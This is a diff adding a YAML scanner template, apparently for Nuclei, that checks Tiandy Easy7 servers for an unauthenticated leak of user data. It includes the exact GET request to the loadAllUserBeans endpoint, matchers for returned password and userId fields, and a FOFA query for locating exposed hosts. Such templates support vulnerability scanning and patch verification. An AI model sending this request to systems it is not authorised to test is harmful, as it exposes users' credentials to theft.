@@ -1,0 +1,39 @@
+id: tiandy-easy7-loadalluserbeans-info-leak
+
+info:
+  name: 天地伟业Easy7 loadAllUserBeans 敏感信息泄露
+  author: Tjpan
+  severity: high
+  classification:
+    cwe-id:
+      - 200
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 7.5
+  tags: tiandy, easy7, info-leak, unauth
+  metadata:
+    fofa-query: app="Tiandy-Easy7"
+    product: 天地伟业Easy7
+    vendor: 天地伟业
+
+http:
+  - raw:
+      - |
+        GET /Easy7/rest/user/loadAllUserBeans HTTP/1.1
+        Host: {{Hostname}}
+        Accept-Encoding: gzip, deflate
+        Accept-Language: zh-CN,zh;q=0.9,zh-TW;q=0.8,zh-HK;q=0.7,en-US;q=0.6,en;q=0.5
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:147.0) Gecko/20100101 Firefox/147.0
+        Accept: application/json, text/javascript, */*; q=0.01
+        Connection: keep-alive
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        condition: and
+        words:
+          - '"password":"'
+          - '"userId":"'
